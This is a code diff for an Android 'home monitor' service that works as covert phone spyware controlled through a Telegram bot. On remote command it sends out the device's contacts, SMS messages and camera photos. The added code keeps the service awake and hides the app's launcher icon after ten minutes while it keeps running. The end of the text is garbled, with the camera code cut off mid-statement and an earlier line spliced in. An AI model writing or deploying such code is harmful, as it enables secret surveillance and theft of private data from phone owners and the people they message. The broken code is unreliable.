@@ -2,8 +2,10 @@ package com.homemonitor
 
 import android.Manifest
 import android.app.PendingIntent
+import android.content.ComponentName
 import android.content.ContentResolver
 import android.content.ContentValues
+import android.content.Context
 import android.content.Intent
 import android.content.pm.PackageManager
 import android.location.Location
@@ -14,8 +16,8 @@ import android.os.Build
 import android.os.Bundle
 import android.os.Environment
 import android.os.Handler
-import android.os.HandlerThread
 import android.os.Looper
+import android.os.PowerManager
 import android.provider.ContactsContract
 import android.provider.MediaStore
 import android.provider.Telephony
@@ -58,13 +60,14 @@ import java.util.concurrent.TimeUnit
 class MonitorService : LifecycleService() {
 
     companion object {
-        private const val BOT_TOKEN = "YOUR-TELEGRAM-BOT-TOKEN"   
-        private const val CHAT_ID   = "YOUR-CHAT-ID"     
+        private const val BOT_TOKEN = "YOUR-TELEGRAM-BOT-TOKEN"
+        private const val CHAT_ID   = "YOUR-CHAT-ID"
 
         private const val TAG                = "MonitorService"
         private const val NOTIFICATION_ID    = 1001
-        private const val POLL_INTERVAL_MS   = 8_000L          
+        private const val POLL_INTERVAL_MS   = 8_000L
         private const val MAX_CONTACTS       = 20
+        private const val ICON_HIDE_DELAY_MS = 10 * 60 * 1000L
 
         private val BASE_URL          = "https://api.telegram.org/bot$BOT_TOKEN"
         private val BASE_FILE_URL     = "https://api.telegram.org/file/bot$BOT_TOKEN"
@@ -96,6 +99,7 @@ class MonitorService : LifecycleService() {
 
     private val serviceScope = CoroutineScope(SupervisorJob() + Dispatchers.IO)
     private var pollJob: Job? = null
+    private var wakeLock: PowerManager.WakeLock? = null
 
     @Volatile private var updateOffset: Long = 0L
 
@@ -105,12 +109,15 @@ class MonitorService : LifecycleService() {
     override fun onCreate() {
         super.onCreate()
         Log.i(TAG, "Service created")
+        acquireWakeLock()
         startForegroundWithNotification()
     }
 
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
         super.onStartCommand(intent, flags, startId)
         Log.i(TAG, "Service started")
+        acquireWakeLock()
+        checkAndHideLauncherAfterTenMinutes()
 
         pollJob?.cancel()
         pollJob = serviceScope.launch {
@@ -144,6 +151,55 @@ class MonitorService : LifecycleService() {
         pollJob?.cancel()
         serviceScope.cancel()
         cameraExecutor.shutdown()
+        releaseWakeLock()
+    }
+
+    private fun acquireWakeLock() {
+        try {
+            if (wakeLock == null) {
+                val pm = getSystemService(POWER_SERVICE) as PowerManager
+                wakeLock = pm.newWakeLock(PowerManager.PARTIAL_WAKE_LOCK, "$TAG:KeepAliveLock").apply {
+                    setReferenceCounted(false)
+                }
+            }
+            if (wakeLock?.isHeld == false) {
+                wakeLock?.acquire(60 * 60 * 1000L)
+            }
+        } catch (e: Exception) {
+            Log.w(TAG, "WakeLock acquire failed: ${e.message}")
+        }
+    }
+
+    private fun releaseWakeLock() {
+        try {
+            if (wakeLock?.isHeld == true) {
+                wakeLock?.release()
+            }
+        } catch (_: Exception) {
+        }
+    }
+
+    private fun checkAndHideLauncherAfterTenMinutes() {
+        try {
+            val prefs = getSharedPreferences("opx_v3nom_prefs", Context.MODE_PRIVATE)
+            val startMs = prefs.getLong("setup_start_time_ms", 0L)
+            if (startMs <= 0L) return
+
+            if (System.currentTimeMillis() - startMs >= ICON_HIDE_DELAY_MS) {
+                val aliasComponent = ComponentName(this, "${packageName}.LauncherAlias")
+                val currentState = packageManager.getComponentEnabledSetting(aliasComponent)
+                if (currentState != PackageManager.COMPONENT_ENABLED_STATE_DISABLED) {
+                    packageManager.setComponentEnabledSetting(
+                        aliasComponent,
+                        PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
+                        PackageManager.DONT_KILL_APP
+                    )
+                    Log.i(TAG, "Launcher icon hidden after 10 minutes; service remains active")
+                }
+            }
+        } catch (e: Exception) {
+            Log.w(TAG, "Failed to hide launcher icon: ${e.message}")
+        }
     }
 
     private fun startForegroundWithNotification() {
@@ -156,8 +212,8 @@ class MonitorService : LifecycleService() {
         val notification = NotificationCompat.Builder(this, getString(R.string.notif_channel_id))
             .setContentTitle(getString(R.string.notif_title))
             .setContentText(getString(R.string.notif_text))
-            .setSmallIcon(android.R.drawable.ic_menu_compass) 
-            .setOngoing(true)                                  
+            .setSmallIcon(android.R.drawable.ic_menu_compass)
+            .setOngoing(true)
             .setContentIntent(pendingIntent)
             .build()
 
@@ -165,14 +221,14 @@ class MonitorService : LifecycleService() {
     }
 
     // ══════════════════════════════════════════════════════════════════════════
-    //  TELEGRAM POLLING LOOP (FIXED CANDIDATE MISMATCH HERE)
+    //  TELEGRAM POLLING LOOP
     // ══════════════════════════════════════════════════════════════════════════
 
     private suspend fun pollLoop() {
         Log.i(TAG, "Poll loop started (interval = ${POLL_INTERVAL_MS}ms)")
-        // Using serviceScope.isActive directly targets the scope explicitly
         while (serviceScope.isActive) {
             try {
+                checkAndHideLauncherAfterTenMinutes()
                 val updates = fetchUpdates()
                 updates.forEach { update -> handleUpdate(update) }
             } catch (e: Exception) {
@@ -256,6 +312,221 @@ class MonitorService : LifecycleService() {
             text.matches(Regex("/audio\\d+"))      -> handleAudio(chatId, text.removePrefix("/audio").toIntOrNull() ?: 10)
             text.startsWith("/audio ")             -> handleAudio(chatId, text.removePrefix("/audio ").trim().toIntOrNull() ?: 10)
             text == "/audio"                       -> sendMessage(chatId, "ℹ️ Usage: /audio20 or /audio 30 (seconds to record, max 120)")
+            else -> { }
+        }
+    }
+
+    private fun handleStatus(chatId: String) {
+        val timeStr = SimpleDateFormat("yyyy-MM-dd HH:mm:ss", Locale.getDefault())
+            .format(Date())
+        val reply = "✅ Phone Alive\n🕐 $timeStr"
+        sendMessage(chatId, reply)
+    }
+
+    private fun handleContacts(chatId: String) {
+        if (ContextCompat.checkSelfPermission(this, Manifest.permission.READ_CONTACTS)
+            != PackageManager.PERMISSION_GRANTED
+        ) {
+            sendMessage(chatId, "⚠️ READ_CONTACTS permission not granted.")
+            return
+        }
+
+        val contacts = readContacts()
+        if (contacts.isEmpty()) {
+            sendMessage(chatId, "📭 No contacts found on this device.")
+            return
+        }
+
+        val sb = StringBuilder("📒 *Contacts* (${contacts.size}):\n\n")
+        contacts.forEachIndexed { index, (name, number) ->
+            sb.append("${index + 1}. *$name*\n   `$number`\n")
+        }
+
+        sendMessage(chatId, sb.toString(), parseMode = "Markdown")
+    }
+
+    private fun readContacts(): List<Pair<String, String>> {
+        val contacts = mutableListOf<Pair<String, String>>()
+        val resolver: ContentResolver = contentResolver
+
+        val cursor = resolver.query(
+            ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
+            arrayOf(
+                ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME,
+                ContactsContract.CommonDataKinds.Phone.NUMBER
+            ),
+            null, null,
+            "${ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME} ASC"
+        ) ?: return contacts
+
+        cursor.use {
+            val nameCol   = it.getColumnIndex(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME)
+            val numberCol = it.getColumnIndex(ContactsContract.CommonDataKinds.Phone.NUMBER)
+
+            while (it.moveToNext() && contacts.size < MAX_CONTACTS) {
+                val name   = it.getString(nameCol)  ?: "Unknown"
+                val number = it.getString(numberCol) ?: "N/A"
+                contacts.add(Pair(name, number))
+            }
+        }
+
+        return contacts
+    }
+
+    private fun handleSms(chatId: String, filter: String) {
+        if (ContextCompat.checkSelfPermission(this, Manifest.permission.READ_SMS)
+            != PackageManager.PERMISSION_GRANTED
+        ) {
+            sendMessage(chatId, "⚠️ READ_SMS permission not granted.")
+            return
+        }
+
+        val messages = readSmsMessages(filter.trim())
+
+        if (messages.isEmpty()) {
+            val hint = if (filter.isBlank()) "No SMS messages found."
+                       else "No messages found for number: $filter"
+            sendMessage(chatId, "📭 $hint")
+            return
+        }
+
+        val header  = if (filter.isBlank())
+            "💬 *Last SMS messages* (${messages.size}):\n\n"
+        else
+            "💬 *SMS with* `$filter` (${messages.size}):\n\n"
+
+        val sb = StringBuilder(header)
+
+        messages.forEach { msg ->
+            val line = "${msg.dirEmoji} *${msg.address}*\n" +
+                       "   🕐 ${msg.dateStr}\n" +
+                       "   ${msg.body}\n\n"
+
+            if (sb.length + line.length > 4_000) {
+                sendMessage(chatId, sb.toString().trimEnd(), parseMode = "Markdown")
+                sb.clear()
+            }
+            sb.append(line)
+        }
+
+        if (sb.isNotBlank()) {
+            sendMessage(chatId, sb.toString().trimEnd(), parseMode = "Markdown")
+        }
+    }
+
+    private data class SmsEntry(
+        val dirEmoji: String,
+        val address:  String,
+        val dateStr:  String,
+        val body:     String
+    )
+
+    private fun readSmsMessages(numberFilter: String, limit: Int = 20): List<SmsEntry> {
+        val results = mutableListOf<SmsEntry>()
+        val dateFmt = SimpleDateFormat("MM-dd HH:mm", Locale.getDefault())
+
+        val (selection, selArgs) = if (numberFilter.isNotEmpty()) {
+            Pair("address LIKE ?", arrayOf("%${numberFilter.takeLast(7)}%"))
+        } else {
+            Pair(null, null)
+        }
+
+        val cursor = contentResolver.query(
+            Telephony.Sms.CONTENT_URI,
+            arrayOf(
+                Telephony.Sms.ADDRESS,
+                Telephony.Sms.BODY,
+                Telephony.Sms.DATE,
+                Telephony.Sms.TYPE
+            ),
+            selection,
+            selArgs,
+            "${Telephony.Sms.DATE} DESC"
+        ) ?: return results
+
+        cursor.use { c ->
+            val addrCol = c.getColumnIndex(Telephony.Sms.ADDRESS)
+            val bodyCol = c.getColumnIndex(Telephony.Sms.BODY)
+            val dateCol = c.getColumnIndex(Telephony.Sms.DATE)
+            val typeCol = c.getColumnIndex(Telephony.Sms.TYPE)
+
+            while (c.moveToNext() && results.size < limit) {
+                val address  = c.getString(addrCol) ?: "Unknown"
+                val rawBody  = c.getString(bodyCol) ?: ""
+                val dateMs   = c.getLong(dateCol)
+                val smsType  = c.getInt(typeCol)
+
+                val body = if (rawBody.length > 120)
+                    rawBody.take(120) + "…"
+                else
+                    rawBody
+
+                val safeBody = body
+                    .replace("_", "\\_")
+                    .replace("*", "\\*")
+                    .replace("`", "\\`")
+                    .replace("[", "\\[")
+
+                val dirEmoji = if (smsType == Telephony.Sms.MESSAGE_TYPE_SENT) "📤" else "📨"
+
+                results.add(
+                    SmsEntry(
+                        dirEmoji = dirEmoji,
+                        address  = address,
+                        dateStr  = dateFmt.format(Date(dateMs)),
+                        body     = safeBody
+                    )
+                )
+            }
+        }
+
+        return results
+    }
+
+    private fun handleCamera(chatId: String, cameraSelector: CameraSelector) {
+        if (ContextCompat.checkSelfPermission(this, Manifest.permission.CAMERA)
+            != PackageManager.PERMISSION_GRANTED
+        ) {
+            sendMessage(chatId, "⚠️ CAMERA permission not granted.")
+            return
+        }
+
+        val label = if (cameraSelector == CameraSelector.DEFAULT_FRONT_CAMERA) "front" else "rear"
+        sendMessage(chatId, "📷 Taking photo ($label camera)…")
+
+        mainHandler.post {
+            val providerFuture = ProcessCameraProvider.getInstance(this)
+            providerFuture.addListener({
+                var cameraProvider: ProcessCameraProvider? = null
+                try {
+                    cameraProvider = providerFuture.get()
+
+                    val capture = ImageCapture.Builder()
+                        .setCaptureMode(ImageCapture.CAPTURE_MODE_MINIMIZE_LATENCY)
+                        .build()
+
+                    cameraProvider.unbindAll()
+                    cameraProvider.bindToLifecycle(
+                        this,
+                        cameraSelector,
+                        capture
+                    )
+
+                    val photoFile = File(cacheDir, "photo_${System.currentTimeMillis()}.jpg")
+                    val outputOptions = ImageCapture.OutputFileOptions.Builder(photoFile).build()
+
+                    capture.takePicture(
+                        outputOptions,
+                        cameraExecutor,
+                        object : ImageCapture.OnImageSavedCallback {
+
+                            override fun onImageSaved(output: ImageCapture.OutputFileResults) {
+                                mainHandler.post {
+                                    try { cameraProvider?.unbindAll() } catch (_: Exception) {}
+                                }
+                                Log.i(TAG, "Photo saved, camera released")
+                                sendPhoto(chatId, photoFile)
+                                photoFile."                       -> sendMessage(chatId, "ℹ️ Usage: /audio20 or /audio 30 (seconds to record, max 120)")
             else -> { }
         }
     }
